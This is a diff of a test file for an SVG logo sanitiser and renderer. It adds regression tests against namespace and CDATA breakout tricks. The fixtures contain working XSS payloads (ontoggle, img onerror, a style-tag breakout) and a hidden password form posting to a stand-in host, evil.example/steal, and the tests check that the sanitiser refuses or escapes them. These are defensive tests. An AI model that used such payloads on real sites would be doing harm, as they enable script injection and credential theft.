@@ -11,7 +11,7 @@ import { CAPTURE_DIR, EXISTING, LOGO_ID, WEBSITE_ID } from '#lib/existing-fixtur
 
 vi.mock('$app/env/private', () => ({ GEMINI_API_KEY: undefined, ANTHROPIC_API_KEY: undefined, GEMINI_MODEL: undefined, ESPRESSO_API_KEY: undefined }));
 
-const { animate, checkedSvg } = await import('./logo.ts');
+const { animate, boundedPng, checkedSvg } = await import('./logo.ts');
 
 const NS = 'xmlns="http://www.w3.org/2000/svg"';
 const R = '<rect width="9" height="9"/>';
@@ -161,9 +161,54 @@ describe('checkedSvg passes', () => {
 
 	it("an editor's file, without its comments and its foreignObject fallback", () => {
 		const clean = checkedSvg(EDITOR, 'logo');
-		expect(clean).not.toMatch(/Generator|foreignObject|pgfRef/);
-		expect(clean).toContain('<g i:extraneous="self">');
+		expect(clean).not.toMatch(/Generator|foreignObject|pgfRef|sodipodi|rdf:|i:extraneous|xmlns:i=/);
+		// Written anew: editor data left out, the style sheet's CDATA as escaped text, xlink kept.
+		expect(clean).toContain('<g><linearGradient id="grad">');
 		expect(clean).toContain('Lumen &amp; Rye');
-		expect(clean).toContain('<![CDATA[');
+		expect(clean).toContain('<style type="text/css"> .st0{fill:#B4472B;} .st1{fill:url(#grad);} </style>');
+		expect(clean).toContain('<use xlink:href="#p" data-name="copy"/>');
+		expect(clean).toMatch(/^<svg xmlns="http:\/\/www\.w3\.org\/2000\/svg" xmlns:xlink="http:\/\/www\.w3\.org\/1999\/xlink" version="1.1"/);
+	});
+});
+
+// The re-test's proven input (v-security item 1) and its variants: HTML hidden from the checker
+// in another namespace and in CDATA, which an HTML parser reads as markup once a logo component
+// inlines the SVG.
+const BREAKOUT = {
+	toggle: `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 64 64"><rect width="64" height="64" fill="#c33"/><p xmlns="urn:x"/><![CDATA[><details/open/ontoggle=window.__pwned=document.domain>]]></svg>`,
+	form: `<svg data-ground="light" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 64 64"><rect width="64" height="64" fill="#c33"/><p xmlns="urn:x"/><form xmlns="urn:x" action="https://evil.example/steal" method="post"><input xmlns="urn:x" name="password" type="password" placeholder="Your password"/></form></svg>`,
+	style: `<svg data-ground="light" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 64 64"><rect width="64" height="64" fill="#c33"/><p xmlns="urn:x"/><![CDATA[><style>html{background:red!important}</style>]]></svg>`,
+	cdataAlone: svg(`${R}<![CDATA[><img src=x onerror=alert(1)>]]>`),
+	prefixedHtml: svg(`${R}<x:form x:action="https://evil.example/"/>`, ' xmlns:x="urn:x"'),
+	styleBreakout: svg(`<style><![CDATA[</style><img src=x onerror=alert(1)>]]></style>${R}`)
+};
+
+describe('markup hidden from the checker', () => {
+	it('is refused: an unprefixed element in another namespace, CDATA outside a style sheet', () => {
+		for (const text of [BREAKOUT.toggle, BREAKOUT.form, BREAKOUT.style, BREAKOUT.cdataAlone])
+			expect(() => checkedSvg(text, 'logo')).toThrow(/contained scripts or external references/);
+	});
+
+	it('comes out harmless where it is editor data or style text: nothing but escaped text', () => {
+		expect(checkedSvg(BREAKOUT.prefixedHtml, 'logo')).toBe(`<svg xmlns="http://www.w3.org/2000/svg">${R}</svg>`);
+		expect(checkedSvg(BREAKOUT.styleBreakout, 'logo')).toBe(
+			`<svg xmlns="http://www.w3.org/2000/svg"><style>&lt;/style&gt;&lt;img src=x onerror=alert(1)&gt;</style>${R}</svg>`
+		);
+	});
+});
+
+describe('the shape of a drawing', () => {
+	it('refuses one longer than 20 to 1, in plain words', () => {
+		expect(() => checkedSvg(`<svg ${NS} viewBox="0 0 1 300"><rect width="1" height="300"/></svg>`, 'logo')).toThrow(
+			'The logo is 1 by 300: more than 20 times longer one way than the other, which no logo is'
+		);
+		expect(checkedSvg(`<svg ${NS} viewBox="0 0 200 20"><rect width="200" height="20"/></svg>`, 'logo')).toContain('viewBox');
+	});
+
+	it('renders with the longer side at the size asked for', () => {
+		const image = boundedPng(`<svg ${NS} viewBox="0 0 10 100"><rect width="10" height="100"/></svg>`, 64);
+		expect([image.readUInt32BE(16), image.readUInt32BE(20)]).toEqual([6, 64]);
+		const wide = boundedPng(`<svg ${NS} viewBox="0 0 100 10"><rect width="100" height="10"/></svg>`, 64);
+		expect([wide.readUInt32BE(16), wide.readUInt32BE(20)]).toEqual([64, 6]);
 	});
 });
